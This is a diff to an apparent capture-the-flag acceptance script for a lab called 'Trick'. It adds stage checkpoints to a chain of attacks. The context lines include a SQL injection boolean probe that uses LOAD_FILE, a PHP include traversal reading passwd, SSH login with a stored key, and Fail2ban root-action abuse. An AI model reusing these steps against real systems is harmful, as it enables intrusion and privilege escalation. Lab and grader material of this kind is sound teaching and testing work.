@@ -15,6 +15,9 @@ DATABASE_FLAG = os.environ["EXPECTED_DATABASE_FLAG"]
 FILE_FLAG = os.environ["EXPECTED_FILE_FLAG"]
 USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
 ROOT_FLAG = os.environ["EXPECTED_ROOT_FLAG"]
+TRICK_STAGE = os.environ.get("TRICK_STAGE", "service")
+if TRICK_STAGE not in {"database", "file", "marketing", "service"}:
+    raise SystemExit(f"unknown Trick acceptance stage: {TRICK_STAGE}")
 KEY_PATH = "/tmp/trick-michael-id_rsa"
 
 def run(args, *, timeout=20, check=True, capture=True):
@@ -149,6 +152,9 @@ def main():
     )
     assert database_flag == DATABASE_FLAG
     print("PASS: database Flag recovered")
+    if TRICK_STAGE == "database":
+        print("TRICK DATABASE CHALLENGE ACCEPTED", flush=True)
+        return
     file_path_sql = "0x2f6574632f6e67696e782f61756469742f706179726f6c6c2d61756469742e747874"
     file_probe = "' OR IF(LENGTH(LOAD_FILE(" + file_path_sql + "))>0,1,0)=1 -- -"
     assert login_probe(file_probe) == "1", "MariaDB cannot read the baked File Disclosure Flag"
@@ -160,6 +166,9 @@ def main():
     print("PASS: SQLi Boolean oracle extracted the real MariaDB Challenge Flag")
     print("PASS: LOAD_FILE extracted a separate Flag from a mysql-readable file")
     print("PASS: login SQLi, file-content inference and OS permission boundary")
+    if TRICK_STAGE == "file":
+        print("TRICK FILE DISCLOSURE CHALLENGE ACCEPTED", flush=True)
+        return
 
     print("== Genuine PHP include traversal ==")
     passwd = http(
@@ -188,6 +197,9 @@ def main():
     assert "uid=1001(michael)" in identity and "security" in identity
     actual_user_flag = ssh("cat /home/michael/user.txt").stdout.strip()
     assert actual_user_flag == USER_FLAG
+    if TRICK_STAGE == "marketing":
+        print("TRICK MARKETING ACCESS CHALLENGE ACCEPTED", flush=True)
+        return
     sudo_list = ssh("sudo -n -l").stdout
     assert "/etc/init.d/fail2ban restart" in sudo_list
     permissions = ssh(
@@ -252,6 +264,8 @@ def main():
         time.sleep(2)
     assert root_flag == ROOT_FLAG, f"Fail2ban action did not disclose the real Root Flag: {last_error}"
     print("PASS: modified real iptables-multiport action ran as root and exposed the Root Flag")
+    if TRICK_STAGE == "service":
+        print("TRICK SERVICE RECOVERY CHALLENGE ACCEPTED", flush=True)
 
     print("PASS: complete DNS -> SQLi/FILE -> nested PHP LFI -> SSH -> Fail2ban root-action chain")
 
